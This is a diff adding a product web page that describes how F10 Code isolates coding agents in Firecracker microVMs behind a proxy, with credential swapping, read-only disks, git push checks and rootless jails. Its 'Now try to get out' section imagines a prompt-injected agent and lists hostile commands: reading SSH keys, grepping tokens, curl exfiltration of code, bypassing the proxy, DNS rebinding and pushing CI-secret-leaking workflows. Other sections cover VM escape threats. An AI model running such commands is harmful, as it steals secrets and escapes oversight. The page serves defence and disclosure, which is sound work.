+          d="M3 0h1v2h-1zM6 0h1v2h-1zM9 0h1v2h-1zM12 0h1v2h-1zM2 2h12v1h-12zM0 3h3v1h-3zM13 3h3v1h-3zM2 4h1v2h-1zM4 4h8v1h-8zM13 4h1v2h-1zM4 5h1v6h-1zM11 5h1v6h-1zM0 6h3v1h-3zM13 6h3v1h-3zM2 7h1v2h-1zM13 7h1v2h-1zM0 9h3v1h-3zM13 9h3v1h-3zM2 10h1v2h-1zM13 10h1v2h-1zM4 11h8v1h-8zM0 12h3v1h-3zM13 12h3v1h-3zM2 13h12v1h-12zM3 14h1v2h-1zM6 14h1v2h-1zM9 14h1v2h-1zM12 14h1v2h-1z"
+        />
+        <path fill="#0000aa" d="M3 3h10v1h-10zM3 4h1v8h-1zM12 4h1v8h-1zM3 12h10v1h-10z" />
+        <path fill="#55ffff" d="M5 5h6v1h-6zM5 6h1v5h-1z" />
+        <path fill="#00aaaa" d="M6 6h5v5h-5z" />
+      </symbol>
+      <symbol id="p-plug" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M4 0h2v1h-2zM10 0h2v1h-2zM3 1h1v3h-1zM6 1h1v3h-1zM9 1h1v3h-1zM12 1h1v3h-1zM2 4h12v1h-12zM2 5h1v4h-1zM13 5h1v4h-1zM3 9h1v1h-1zM12 9h1v1h-1zM4 10h8v1h-8zM7 11h3v1h-3zM7 12h1v3h-1zM9 12h1v1h-1zM9 13h4v1h-4zM12 14h1v1h-1zM7 15h6v1h-6z"
+        />
+        <path fill="#c3c3c3" d="M4 1h2v3h-2zM10 1h2v3h-2zM4 6h8v3h-8zM5 9h6v1h-6z" />
+        <path fill="#fff" d="M3 5h10v1h-10zM3 6h1v3h-1zM12 6h1v3h-1zM4 9h1v1h-1zM11 9h1v1h-1z" />
+        <path fill="#808080" d="M8 12h1v2h-1zM8 14h4v1h-4z" />
+      </symbol>
+      <symbol id="p-shield" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M7 0h2v1h-2zM5 1h2v1h-2zM9 1h2v1h-2zM1 2h4v1h-4zM10 2h5v1h-5zM1 3h1v6h-1zM14 3h1v6h-1zM2 9h1v2h-1zM13 9h1v2h-1zM3 11h1v1h-1zM12 11h1v1h-1zM4 12h1v1h-1zM11 12h1v1h-1zM5 13h1v1h-1zM10 13h1v1h-1zM6 14h4v1h-4z"
+        />
+        <path
+          fill="#55ff55"
+          d="M7 1h2v1h-2zM5 2h3v1h-3zM2 3h6v4h-6zM8 7h6v2h-6zM8 9h5v2h-5zM8 11h4v1h-4zM8 12h3v1h-3zM8 13h2v1h-2z"
+        />
+        <path
+          fill="#00aa00"
+          d="M8 2h2v1h-2zM8 3h6v4h-6zM2 7h6v2h-6zM3 9h5v2h-5zM4 11h4v1h-4zM5 12h3v1h-3zM6 13h2v1h-2z"
+        />
+      </symbol>
+      <symbol id="p-moon" viewBox="0 0 16 15">
+        <path
+          fill="#000"
+          d="M5 0h5v1h-5zM3 1h2v1h-2zM9 1h2v1h-2zM2 2h1v1h-1zM7 2h2v1h-2zM11 2h5v1h-5zM1 3h1v2h-1zM6 3h1v1h-1zM11 3h1v1h-1zM15 3h1v1h-1zM5 4h1v4h-1zM11 4h2v1h-2zM14 4h2v1h-2zM0 5h1v5h-1zM11 5h1v2h-1zM13 5h2v1h-2zM15 6h1v1h-1zM11 7h5v1h-5zM6 8h1v1h-1zM7 9h1v1h-1zM14 9h1v1h-1zM1 10h1v2h-1zM8 10h2v1h-2zM12 10h3v1h-3zM10 11h2v1h-2zM14 11h1v1h-1zM2 12h1v1h-1zM13 12h1v1h-1zM3 13h2v1h-2zM11 13h2v1h-2zM5 14h6v1h-6z"
+        />
+        <path
+          fill="#ffff55"
+          d="M5 1h4v1h-4zM3 2h4v1h-4zM2 3h4v1h-4zM2 4h3v1h-3zM1 5h4v3h-4zM1 8h5v1h-5zM1 9h6v1h-6zM2 10h6v1h-6zM2 11h8v1h-8zM12 11h2v1h-2zM3 12h10v1h-10zM5 13h6v1h-6z"
+        />
+        <path fill="#fff" d="M12 3h3v1h-3zM13 4h1v1h-1zM12 5h1v1h-1zM12 6h3v1h-3z" />
+      </symbol>
+      <symbol id="p-wall" viewBox="0 0 16 16">
+        <path
+          fill="#000"
+          d="M0 0h16v1h-16zM0 1h1v2h-1zM6 1h1v2h-1zM13 1h1v2h-1zM15 1h1v2h-1zM0 3h16v1h-16zM0 4h1v2h-1zM3 4h1v2h-1zM10 4h1v2h-1zM15 4h1v2h-1zM0 6h16v1h-16zM0 7h1v2h-1zM6 7h1v2h-1zM13 7h1v2h-1zM15 7h1v2h-1zM0 9h16v1h-16zM0 10h1v2h-1zM3 10h1v2h-1zM10 10h1v2h-1zM15 10h1v2h-1zM0 12h16v1h-16zM0 13h1v2h-1zM6 13h1v2h-1zM13 13h1v2h-1zM15 13h1v2h-1zM0 15h16v1h-16z"
+        />
+        <path
+          fill="#aa0000"
+          d="M1 1h5v2h-5zM7 1h6v2h-6zM14 1h1v2h-1zM1 4h2v2h-2zM4 4h6v2h-6zM11 4h4v2h-4zM1 7h5v2h-5zM7 7h6v2h-6zM14 7h1v2h-1zM1 10h2v2h-2zM4 10h6v2h-6zM11 10h4v2h-4zM1 13h5v2h-5zM7 13h6v2h-6zM14 13h1v2h-1z"
+        />
+      </symbol>
+      <symbol id="p-cracker" viewBox="0 0 21 40">
+        <path
+          fill="#808080"
+          d="M13 6h1v1h-1zM12 7h1v1h-1zM11 8h1v2h-1zM10 10h1v1h-1zM9 11h1v3h-1z"
+        />
+        <path
+          fill="#c3c3c3"
+          d="M14 6h1v1h-1zM13 7h1v1h-1zM12 8h1v2h-1zM11 10h1v1h-1zM10 11h1v3h-1z"
+        />
+        <path fill="#000" d="M1 14h19v26h-19z" />
+        <path fill="#ffaa00" d="M2 15h17v2h-17zM2 37h17v2h-17z" />
+        <path fill="#aa0000" d="M2 18h17v3h-17zM2 32h17v4h-17z" />
+        <path fill="#ffff55" d="M2 22h17v9h-17zM3 15h3v2h-3zM3 37h3v2h-3z" />
+        <path fill="#ff5555" d="M3 18h3v3h-3zM3 32h3v4h-3z" />
+        <path
+          fill="#000"
+          d="M5 24h3v1h-3zM10 24h1v1h-1zM13 24h3v1h-3zM5 25h1v1h-1zM9 25h2v1h-2zM13 25h1v3h-1zM15 25h1v3h-1zM5 26h2v1h-2zM10 26h1v2h-1zM5 27h1v2h-1zM9 28h3v1h-3zM13 28h3v1h-3z"
+        />
+      </symbol>
+      <symbol id="p-spark" viewBox="0 0 11 11">
+        <path
+          fill="#ffff55"
+          d="M5 0h1v3h-1zM1 1h1v1h-1zM9 1h1v1h-1zM4 3h1v2h-1zM6 3h1v2h-1zM0 5h4v1h-4zM7 5h4v1h-4zM4 6h1v2h-1zM6 6h1v2h-1zM5 8h1v3h-1zM1 9h1v1h-1zM9 9h1v1h-1z"
+        />
+        <path
+          fill="#ffaa00"
+          d="M2 2h1v1h-1zM8 2h1v1h-1zM3 3h1v1h-1zM7 3h1v1h-1zM3 7h1v1h-1zM7 7h1v1h-1zM2 8h1v1h-1zM8 8h1v1h-1z"
+        />
+        <path fill="#fff" d="M5 3h1v2h-1zM4 5h3v1h-3zM5 6h1v2h-1z" />
+      </symbol>
+    </svg>
+    <main>
+      <section class="intro">
+        <div class="wrap hero">
+          <div>
+            <h1>
+              <span>The VM</span> <span>is the</span> <span><em>easy part.</em></span>
+            </h1>
+            <p class="lede">
+              F10 Code runs every agent in a
+              <a href="https://firecracker-microvm.github.io/">Firecracker</a> microVM. But a sealed
+              VM is no use: the agent needs Claude, your code and some of the internet. This page
+              shows how we let those in, and keep the rest out.
+            </p>
+          </div>
+          <div class="origin">
+            <div class="cracker">
+              <svg class="px" width="168" height="320" aria-hidden="true">
+                <use href="#p-cracker" /></svg
+              ><svg class="px spark" width="88" height="88" aria-hidden="true">
+                <use href="#p-spark" />
+              </svg>
+            </div>
+            <div class="screen">
+              <pre class="name" aria-hidden="true"><b>F</b>irecracker
+ <i>1234567890</i>
+<b>F10</b></pre>
+              <p>That's where the name comes from: an F and ten more letters.</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section id="box">
+        <div class="wrap">
+          <h2>What Firecracker does, and what it leaves to us</h2>
+          <p class="lede">
+            Amazon made Firecracker to run many customers' code on the same servers. It's small,
+            open source and very good at running sealed VMs.
+          </p>
+          <div class="two">
+            <div>
+              <h3>Firecracker gives us</h3>
+              <ul class="plain">
+                <li>
+                  <svg class="px" width="48" height="48" aria-hidden="true">
+                    <use href="#p-chip" /></svg
+                  ><span>A separate Linux for the agent, walled off by your processor.</span>
+                </li>
+                <li>
+                  <svg class="px" width="48" height="48" aria-hidden="true">
+                    <use href="#p-plug" /></svg
+                  ><span>Very few virtual devices, so there's little to attack.</span>
+                </li>
+                <li>
+                  <svg class="px" width="33" height="33" aria-hidden="true">
+                    <use href="#p-lock" /></svg
+                  ><span>Limits on what Firecracker itself can do on your computer.</span>
+                </li>
+                <li>
+                  <svg class="px" width="48" height="45" aria-hidden="true">
+                    <use href="#p-moon" /></svg
+                  ><span>A way to save an idle VM to disk and wake it up later.</span>
+                </li>
+              </ul>
+            </div>
+            <div>
+              <h3>We build</h3>
+              <ul class="plain">
+                <li>
+                  <svg class="px" width="48" height="45" aria-hidden="true">
+                    <use href="#p-globe" /></svg
+                  ><span>Access to Claude and the internet, without a network card.</span>
+                </li>
+                <li>
+                  <svg class="px" width="48" height="27" aria-hidden="true">
+                    <use href="#p-key" /></svg
+                  ><span>Use of your logins, without handing them over.</span>
+                </li>
+                <li>
+                  <svg class="px" width="48" height="48" aria-hidden="true">
+                    <use href="#p-branch" /></svg
+                  ><span>A way for your code to get in, and the agent's work to get out.</span>
+                </li>
+                <li>
+                  <svg class="px" width="48" height="48" aria-hidden="true">
+                    <use href="#p-wall" /></svg
+                  ><span>A second wall around Firecracker, without root.</span>
+                </li>
+              </ul>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section id="network">
+        <div class="wrap">
+          <h2>There is no network card</h2>
+          <p class="lede">
+            The usual way is to connect a VM to the network, then block parts of it. We never
+            connect it. The VM can only talk to our proxy, a program on your computer that decides
+            what gets through. Each VM has its own line to it, so an agent can't pretend to be
+            another one.
+          </p>
+          <div class="way">
+            <div class="frame vm">
+              <p class="title">VM</p>
+              <svg class="px" width="96" height="96" aria-hidden="true"><use href="#p-agent" /></svg
+              ><b>The agent</b><span>No network card, no DNS</span>
+            </div>
+            <div class="wire"></div>
+            <div class="gate">
+              <svg class="px" width="64" height="60" aria-hidden="true">
+                <use href="#p-shield" /></svg
+              ><b>The proxy</b>
+            </div>
+            <ul class="lanes">
+              <li>
+                <svg class="px" width="48" height="42" aria-hidden="true">
+                  <use href="#p-chat" />
+                </svg>
+                <div><b>Claude</b><span>Only sending messages and counting tokens.</span></div>
+              </li>
+              <li>
+                <svg class="px" width="48" height="42" aria-hidden="true">
+                  <use href="#p-repo" />
+                </svg>
+                <div>
+                  <b>Your repository</b
+                  ><span>Only this project's, and it can push to only one branch.</span>
+                </div>
+              </li>
+              <li>
+                <svg class="px" width="48" height="45" aria-hidden="true">
+                  <use href="#p-tools" />
+                </svg>
+                <div>
+                  <b>Tools</b><span>A few of the app's own, and MCP servers you allow.</span>
+                </div>
+              </li>
+              <li>
+                <svg class="px" width="48" height="45" aria-hidden="true">
+                  <use href="#p-globe" />
+                </svg>
+                <div>
+                  <b>Hosts you allow</b
+                  ><span>Only over HTTPS, and never at a private address, like your router's.</span>
+                </div>
+              </li>
+              <li class="blocked">
+                <svg class="px" width="48" height="48" aria-hidden="true">
+                  <use href="#p-stop" />
+                </svg>
+                <div>
+                  <b>Anything else</b
+                  ><span>Blocked. If it happens while the agent works, the thread shows you.</span>
+                </div>
+              </li>
+            </ul>
+          </div>
+          <div class="text">
+            <h3>The agent never gets your login</h3>
+            <p>
+              Claude Code in the VM has a fake login. When it sends a request, the proxy swaps in
+              the real one, outside the VM. Logins you add for other hosts, such as a private
+              registry, work the same way. Add them only for hosts you trust: one that repeats the
+              login in its answer would show it to the agent.
+            </p>
+          </div>
+          <div class="swap">
+            <div class="end">
+              <svg class="px" width="80" height="45" aria-hidden="true">
+                <use href="#p-fakekey" /></svg
+              ><b>A fake login</b><span>what the agent sends</span>
+            </div>
+            <div class="wire"></div>
+            <div class="gate">
+              <svg class="px" width="64" height="60" aria-hidden="true">
+                <use href="#p-shield" /></svg
+              ><b>The proxy</b>
+            </div>
+            <div class="wire"></div>
+            <div class="end">
+              <svg class="px" width="80" height="45" aria-hidden="true"><use href="#p-key" /></svg
+              ><b class="ok">Your login</b><span>what Anthropic gets</span>
+            </div>
+          </div>
+          <div class="text">
+            <h3>Does the proxy read my traffic?</h3>
+            <p>
+              Not for hosts you just allow: that traffic stays encrypted. It does open requests to
+              Claude, your repository, the tools and hosts you added a login for, because it has to
+              check them or put the login in. That happens on your computer, not on our servers.
+            </p>
+            <h3>Can the agent allow a host itself?</h3>
+            <p>
+              No. The list is in the app's settings, where the agent can't get at it. We don't keep
+              it in the repository, because the agent can edit that.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <section id="files">
+        <div class="wrap">
+          <h2>One disk it can write to</h2>
+          <p class="lede">
+            The VM shares no folders with your computer. It gets its own disks, and the agent can
+            change only one of them. A project's threads share the others, so a new thread doesn't
+            need its own copy of the whole project.
+          </p>
+          <ul class="stack">
+            <li class="rw">
+              <svg class="px" width="48" height="45" aria-hidden="true"><use href="#p-disk" /></svg>
+              <b>The thread's disk</b><span>The agent's work and its home folder</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-pencil" /></svg
+                >writable</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" />
+              </svg>
+              <b>Your project</b
+              ><span
+                >Its Git repository with all branches, but no stashes or uncommitted changes</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" />
+              </svg>
+              <b>Project setup</b><span>What your setup script installs, if you have one</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" />
+              </svg>
+              <b>Claude Code</b><span>Checked to be the real one from Anthropic</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" />
+              </svg>
+              <b>Your Claude config</b
+              ><span
+                >CLAUDE.md, skills and plugins, but never settings.json. You can turn this off</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" />
+              </svg>
+              <b>Our helper</b><span>Runs commands in the VM for the app</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+            <li>
+              <svg class="px" width="48" height="45" aria-hidden="true">
+                <use href="#p-disk-ro" /></svg
+              ><b>Linux</b><span>The same for every VM</span
+              ><span class="mode"
+                ><svg class="px" width="22" height="22" aria-hidden="true">
+                  <use href="#p-lock" /></svg
+                >read-only</span
+              >
+            </li>
+          </ul>
+          <div class="two">
+            <div>
+              <h3>We don't open the agent's disk</h3>
+              <p>
+                An agent could rig its disk to attack the computer that opens it. So yours never
+                does. When you look at a file in the app, the app asks the VM for it.
+              </p>
+            </div>
+            <div>
+              <h3>Setup runs in a VM too</h3>
+              <p>
+                Your setup script gets a VM of its own. We use the version committed on the branch
+                you have checked out, so an agent on another branch can't change it for other
+                threads.
+              </p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section id="git">
+        <div class="wrap">
+          <h2>Work comes out through git push</h2>
+          <p class="lede">
+            The agent just runs <code>git push</code>. Here's what happens on your computer before
+            the work reaches your repository.
+          </p>
+          <ol class="steps">
+            <li>
+              <div class="cell">
+                <svg class="px" width="80" height="80" aria-hidden="true">
+                  <use href="#p-crate" />
+                </svg>
+              </div>
+              <h3>We hold it back</h3>
+              <p>The push waits outside your repository while Git checks it for damage.</p>
+            </li>
+            <li>
+              <div class="cell">
+                <svg class="px" width="80" height="80" aria-hidden="true">
+                  <use href="#p-branch" />
+                </svg>
+              </div>
+              <h3>Only its own branch</h3>
+              <p>The agent can't push to other branches or tags, or delete its branch.</p>
+            </li>
+            <li>
+              <div class="cell">
+                <svg class="px" width="80" height="65" aria-hidden="true">
+                  <use href="#p-cloud" />
+                </svg>
+              </div>
+              <h3>Your remote goes first</h3>
+              <p>
+                Your computer sends the branch on to GitHub, or wherever your remote is, with your
+                login. The VM never sees that login. If the remote says no, your repository stays as
+                it was, and the agent finds out why. The agent can also skip the remote and push
+                only to your repository.
+              </p>
+            </li>
+            <li>
+              <div class="cell">
+                <svg class="px" width="80" height="70" aria-hidden="true">
+                  <use href="#p-repo" />
+                </svg>
+              </div>
+              <h3>Then your repository takes it</h3>
+              <p>
+                Now you can review the branch. If you have that branch checked out, your files
+                change too. With uncommitted changes there, the push is refused instead.
+              </p>
+            </li>
+          </ol>
+          <div class="text">
+            <h3>Git can run programs</h3>
+            <p>
+              Git hooks, for example, are scripts that Git starts by itself, and an agent could push
+              one that attacks you. So when the app uses Git on your computer, hooks are off. If
+              your Git settings could run a file from the project some other way, the app blocks
+              that or doesn't use Git there at all. Your hooks still run inside the VM.
+            </p>
+            <p>
+              That covers only the app. Git you run yourself follows your own settings, hooks
+              included, so look at an agent's branch before you check it out.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <section id="try">
+        <div class="wrap">
+          <div class="head">
+            <svg class="px" width="112" height="112" aria-hidden="true">
+              <use href="#p-rogue" />
+            </svg>
+            <h2>Now try to get out</h2>
+          </div>
+          <p class="lede">
+            Say the agent reads an issue that turns it against you. Pick what it tries.
+          </p>
+          <details>
+            <summary>cat ~/.ssh/id_ed25519</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>No such file. Your home folder isn't in the VM, so there's nothing to find.</p>
+            </div>
+          </details>
+          <details>
+            <summary>env | grep TOKEN</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>Only the fake login. Your environment variables stay on your computer.</p>
+            </div>
+          </details>
+          <details>
+            <summary>curl https://example.com --data @code.zip</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>
+                Blocked, and nothing reaches example.com. You see it in the thread and can allow the
+                host.
+              </p>
+            </div>
+          </details>
+          <details>
+            <summary>curl --noproxy '*' https://example.com</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>Fails. Without the proxy there's no network at all.</p>
+            </div>
+          </details>
+          <details>
+            <summary>curl https://allowed.example # its DNS now points at your router</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>
+                Blocked. The proxy checks where the name really leads, and refuses private
+                addresses.
+              </p>
+            </div>
+          </details>
+          <details>
+            <summary>git push origin HEAD:main</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="32" aria-hidden="true"><use href="#p-stop" /></svg>
+              <p>
+                Refused. It can push only to its own branch, so not to <code>main</code>, unless you
+                started the thread on <code>main</code>.
+              </p>
+            </div>
+          </details>
+          <details>
+            <summary>git push # with a workflow that prints your CI secrets</summary>
+            <div class="fate">
+              <svg class="px" width="32" height="30" aria-hidden="true"><use href="#p-warn" /></svg>
+              <p>
+                <strong class="no">This one can work.</strong> The agent may push to its own branch,
+                and your CI may run what's there. Don't give CI secrets to branches nobody has
+                reviewed.
+              </p>
+            </div>
+          </details>
+        </div>
+      </section>
+
+      <section id="escape">
+        <div class="wrap">
+          <h2>And if it breaks out of the VM?</h2>
+          <p class="lede">
+            It would need a bug in Firecracker or Linux. Those are rare, but they happen, so there
+            are more walls around Firecracker.
+          </p>
+          <div class="two">
+            <div class="frame host">
+              <p class="title">Your computer</p>
+              <div class="ring bricks">
+                <p><b>A user ID of its own</b>Not yours, and not another VM's.</p>
+                <div class="ring bars">
+                  <p><b>A jail</b>No network, and only this VM's files.</p>
+                  <div class="ring checks-ring">
+                    <p>
+                      <b>Limits</b>Linux limits what Firecracker can do, with Landlock and seccomp.
+                    </p>
+                    <div class="frame vm">
+                      <p class="title">VM</p>
+                      <svg class="px" width="80" height="80" aria-hidden="true">
+                        <use href="#p-rogue" />
+                      </svg>
+                    </div>
+                  </div>
+                </div>
+              </div>
+            </div>
+            <div>
+              <h3>All of it without root</h3>
+              <p>
+                Firecracker comes with its own jail, but that needs root. We don't think an app that
+                runs agents should have root on your computer, so we built one that doesn't.
+              </p>
+              <p>
+                Linux can give you spare user IDs, and we use one for each VM. Podman does the same
+                for containers. To your computer, an agent that gets out is a stranger, not you.
+              </p>
+              <p>
+                On Fedora this usually just works. On Ubuntu you first install a small package with
+                sudo. It
+                <a
+                  href="https://github.com/CodeWitchBella/f10code/blob/main/docs/user/vm-threads.md#isolated-vms-on-ubuntu"
+                  >loosens two of Ubuntu's defaults</a
+                >, to about what Fedora has.
+              </p>
+            </div>
+          </div>
+          <div class="text">
+            <h3>Not every computer can do this</h3>
+            <p>
+              The setup above is called <strong>Isolated</strong>. Some servers can't do it and use
+              a weaker one, <strong>Contained</strong>. The app shows which one a thread has. If
+              neither works, the VM doesn't start.
+            </p>
+          </div>
+          <table>
+            <thead>
+              <tr>
+                <td>If it gets out</td>
+                <th scope="col">Isolated</th>
+                <th scope="col">Contained</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <th scope="row">It runs as</th>
+                <td class="ok">a user ID of its own</td>
+                <td class="no">you</td>
+              </tr>
+              <tr>
+                <th scope="row">Reading your files</th>
+                <td class="ok">only ones open to everyone</td>
+                <td class="no">yes</td>
+              </tr>
+              <tr>
+                <th scope="row">Changing your files</th>
+                <td class="ok">no</td>
+                <td class="ok">no, unless it beats the limits too</td>
+              </tr>
+              <tr>
+                <th scope="row">Using the network</th>
+                <td class="ok">no</td>
+                <td class="ok">no, unless it beats the limits too</td>
+              </tr>
+            </tbody>
+          </table>
+          <div class="text">
+            <p>
+              The desktop app always uses Isolated. A server that can use Isolated won't switch to
+              Contained unless you let it.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <section id="proof">
+        <div class="wrap">
+          <div class="head">
+            <svg class="px" width="112" height="105" aria-hidden="true">
+              <use href="#p-shield" />
+            </svg>
+            <h2>We attack it ourselves</h2>
+          </div>
+          <p class="lede">
+            When we change any of this, we run a script that starts a real VM and tries to break the
+            rules from inside. Some of what it checks:
+          </p>
+          <div class="screen proof">
+            <ul>
+              <li>Is there a network card, or DNS?</li>
+              <li>Can it reach your computer, your network or the app's server?</li>
+              <li>Can it talk to anything but the proxy?</li>
+              <li>Can it find a login or a secret we hid on the computer?</li>
+              <li>Can it push to a branch that isn't its own?</li>
+              <li>Can it use an MCP server nobody allowed?</li>
+              <li>Does each VM have its own user ID?</li>
+              <li>Once a VM stops, does it lose access to its files?</li>
+            </ul>
+          </div>
+          <div class="text">
+            <p>
+              You can run
+              <a href="https://github.com/CodeWitchBella/f10code/blob/main/scripts/vm-prove.ts"
+                >the script</a
+              >
+              too. For now we start it by hand, not on every change. It can only show that the
+              attacks we thought of fail. Nobody outside the project has checked our design yet.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <section id="compare">
+        <div class="wrap">
+          <h2>Doesn't Claude Code have a sandbox?</h2>
+          <p class="lede">
+            It does, and it's good at catching mistakes. It's also light: there's no VM to start,
+            and Claude uses the tools you already have. But Anthropic says it
+            <a href="https://code.claude.com/docs/en/sandboxing">“isn't a security boundary”</a>,
+            and suggests a container or a VM for that. We chose the VM.
+          </p>
+          <table>
+            <thead>
+              <tr>
+                <td>As they come</td>
+                <th scope="col">Claude's sandbox</th>
+                <th scope="col">F10 Code</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <th scope="row">What holds it</th>
+                <td>rules in your own system</td>
+                <td class="ok">a VM with its own Linux</td>
+              </tr>
+              <tr>
+                <th scope="row">What's inside</th>
+                <td>the shell commands Claude runs</td>
+                <td class="ok">all of Claude Code</td>
+              </tr>
+              <tr>
+                <th scope="row">What's outside</th>
+                <td class="no">its file tools, hooks and local MCP servers</td>
+                <td>only the MCP servers you allow</td>
+              </tr>
+              <tr>
+                <th scope="row">Reading your files</th>
+                <td class="no">most of them, but not ~/.ssh and some other logins</td>
+                <td class="ok">only the project and your Claude config</td>
+              </tr>
+              <tr>
+                <th scope="row">Leaving on request</th>
+                <td class="no">yes: Claude can ask to run a command outside it</td>
+                <td class="ok">no</td>
+              </tr>
+              <tr>
+                <th scope="row">If it can't start</th>
+                <td class="no">commands run without it, unless you change that</td>
+                <td class="ok">nothing runs</td>
+              </tr>
+              <tr>
+                <th scope="row">Works on</th>
+                <td class="ok">macOS, Linux and WSL2</td>
+                <td class="no">Linux only</td>
+              </tr>
+            </tbody>
+          </table>
+          <div class="two">
+            <div class="text">
+              <h3>Your private PyPI, without the token</h3>
+              <p>
+                Say your project installs packages from a private index. In F10 Code you allow the
+                host, pick
+                <strong>PyPI token</strong> in the project's settings and paste the token there. The
+                agent runs <strong>pip install</strong> with no login at all, and the proxy adds the
+                token on the way out. Private npm registries, GitHub, Artifactory and hosts that
+                want their own header work too.
+              </p>
+            </div>
+            <div class="text">
+              <h3>Can Claude's sandbox do that?</h3>
+              <p>
+                Partly. It can give a command a fake token and swap in the real one, but you have to
+                set that up in its settings file, and it needs an option that's
+                <a
+                  href="https://code.claude.com/docs/en/settings-reference#sandbox-network-tlsterminate"
+                  >still experimental</a
+                >. It looks for the fake token as plain text. That works for npm, but pip encodes
+                its login first, so the swap misses it.
+              </p>
+            </div>
+          </div>
+          <div class="text">
+            <h3>What about Claude Code in the cloud?</h3>
+            <p>
+              That one does use VMs, and keeps your GitHub login outside them. It showed us this
+              could be done, and inspired what we built. But we want to choose the computer our
+              agents run on, and we want the same walls around every agent, not only Claude.*
+            </p>
+            <p>* Only Claude works in F10 Code today. Others are coming soon.</p>
+          </div>
+          <div class="text">
+            <p>
+              We checked this comparison in December 2026, against Anthropic's docs and version
+              0.0.84 of their
+              <a href="https://github.com/anthropics/sandbox-runtime">sandbox code</a>.
+            </p>
+          </div>
+        </div>
+      </section>
+
+      <section id="limits">
+        <div class="wrap">
+          <div class="frame dialog">
+            <p class="title">Before you trust it</p>
+            <svg class="px big" width="80" height="75" aria-hidden="true">
+              <use href="#p-warn" />
+            </svg>
+            <h2>What still gets through</h2>
+            <ul class="checks">
+              <li>
+                <strong>Hosts you allow.</strong> The agent can send them anything in the VM: all
+                branches of your project, your CLAUDE.md, skills and plugins.
+              </li>
+              <li>
+                <strong>MCP servers you allow.</strong> They run on your computer, not in the VM,
+                and the agent can use all their tools.
+              </li>
+              <li>
+                <strong>Its own branch.</strong> The agent can still write bad code. What it pushes
+                goes to your remote before you've seen it, so in a public repository it's public
+                right away.
+              </li>
+              <li>
+                <strong>Logins it can use.</strong> The agent can't see them, but it can use up your
+                Claude limits or API credit, and do anything a login you added allows on that host.
+              </li>
+              <li>
+                <strong>Bugs in our code, or in Linux.</strong> The proxy and our Git code handle
+                what the agent sends, and they run outside the VM and its walls. A bad enough bug
+                there could let it out. So could one in Linux itself, which all the walls depend on.
+              </li>
+            </ul>
+            <div class="ctas">
+              <a class="btn primary" href="/#install">Install F10 Code</a
+              ><a
+                class="btn"
+                href="https://github.com/CodeWitchBella/f10code/blob/main/docs/internals/18_vm-threads.md"
+                >Read every detail</a
+              >
+            </div>
+          </div>
+          <p class="more">
+            Found a way out?
+            <a href="https://github.com/CodeWitchBella/f10code/security/advisories/new"
+              >Tell us privately</a
+            >.
+          </p>
+        </div>
+      </section>
+    </main>
+
+    <footer>
+      <div class="wrap">
+        <a href="/">F10 Code</a> · <a href="/differences">Differences from T3 Code</a> ·
+        <a href="/legal">Legal</a>
+      </div>
+    </footer>
+    <nav class="keys" aria-label="Sections">
+      <a href="#box"><kbd>1</kbd><span>The box</span></a>
+      <a href="#network"><kbd>2</kbd><span>Network</span></a>
+      <a href="#files"><kbd>3</kbd><span>Files</span></a>
+      <a href="#git"><kbd>4</kbd><span>Git</span></a>
+      <a href="#try"><kbd>5</kbd><span>Try it</span></a>
+      <a href="#escape"><kbd>6</kbd><span>Escape</span></a>
+      <a href="#proof"><kbd>7</kbd><span>Proof</span></a>
+      <a href="#compare"><kbd>8</kbd><span>Compare</span></a>
+      <a href="#limits"><kbd>9</kbd><span>Limits</span></a>
+      <a href="/#install"><kbd>F10</kbd><span>Install</span></a>
+    </nav>
+    <script>
+      addEventListener("keydown", (event) => {
+        if (event.shiftKey || event.ctrlKey || event.altKey || event.metaKey) return;
+        const link = [...document.querySelectorAll(".keys a")].find(
+          (a) => a.querySelector("kbd").textContent === event.key,
+        );
+        if (!link) return;
+        event.preventDefault();
+        link.click();
+      });
+    </script>
+  </body>
+</html>
